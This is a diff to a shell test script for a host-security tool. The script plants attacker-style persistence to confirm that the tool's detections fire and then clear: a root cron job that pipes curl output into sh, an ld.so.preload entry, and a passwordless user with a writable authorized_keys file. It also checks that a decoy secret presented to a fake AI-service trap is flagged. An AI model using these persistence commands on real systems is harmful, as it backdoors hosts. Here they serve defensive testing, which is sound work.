@@ -1141,6 +1141,22 @@ for id in EXP-WEB-001 ACCT-001 ACCT-002 FILE-001; do [ "$(st $id)" = fail ] || f
 guard check 2>/dev/null | grep -q "SECRET=1" && fail "a secret was printed"
 rm -rf /var/www/html/.git /var/www/html/.env /tmp/guard-suid /etc/sudoers.d/99-guardtest; userdel -f toor 2>/dev/null
 [ "$(st ACCT-001)" = pass ] || fail "ACCT-001 did not clear"
+mkdir -p /etc/cron.d; echo '* * * * * root curl -s http://127.0.0.1:1/x | sh' > /etc/cron.d/guard-evil
+echo "/lib/$(uname -m)-linux-gnu/libc.so.6" > /etc/ld.so.preload
+useradd -m -s /bin/bash emptyu; passwd -d emptyu >/dev/null; mkdir -p /home/emptyu/.ssh; echo 'ssh-ed25519 AAAA x' > /home/emptyu/.ssh/authorized_keys; chmod 666 /home/emptyu/.ssh/authorized_keys
+for id in PERS-001 PERS-002 ACCT-003 ACCT-004; do [ "$(st $id)" = fail ] || { rm -f /etc/cron.d/guard-evil /etc/ld.so.preload; userdel -rf emptyu 2>/dev/null; fail "$id did not fire"; }; done
+rm -f /etc/cron.d/guard-evil /etc/ld.so.preload; userdel -rf emptyu 2>/dev/null
+for id in PERS-001 PERS-002 ACCT-003 ACCT-004; do s=$(st $id); [ "$s" != fail ] || fail "$id did not clear"; done
+# a password taken from a decoy file and presented to the fake AI service is recognised
+guard decoys plant >/dev/null || fail "plant decoys"
+SEC=$(grep '^DB_PASSWORD=' /var/www/.env.bak | cut -d= -f2)
+[ -n "$SEC" ] || fail "no decoy secret"
+(setpriv --reuid=65534 --regid=65534 --clear-groups guard trap-serve --port 18080 > /tmp/trap.out 2>/dev/null &) ; sleep 1
+curl -s -m 3 http://127.0.0.1:18080/api/tags -H "Authorization: Bearer $SEC" >/dev/null
+curl -s -m 3 http://127.0.0.1:18080/api/tags -H "Authorization: Bearer sk-not-from-here-123456" >/dev/null
+sleep 1; pkill -f "trap-serve --port 18080"; guard decoys remove >/dev/null
+[ "$(sed -n 1p /tmp/trap.out | awk -F'\t' '{print $6}')" = 1 ] || { cat /tmp/trap.out; fail "stolen secret not flagged"; }
+[ "$(sed -n 2p /tmp/trap.out | awk -F'\t' '{print $6}')" = 0 ] || fail "a guess was flagged"
 echo "NC OK"
 NC
   run_remote "$tmp/newchecks-test.sh" | tee "$REPORT/newchecks.txt"
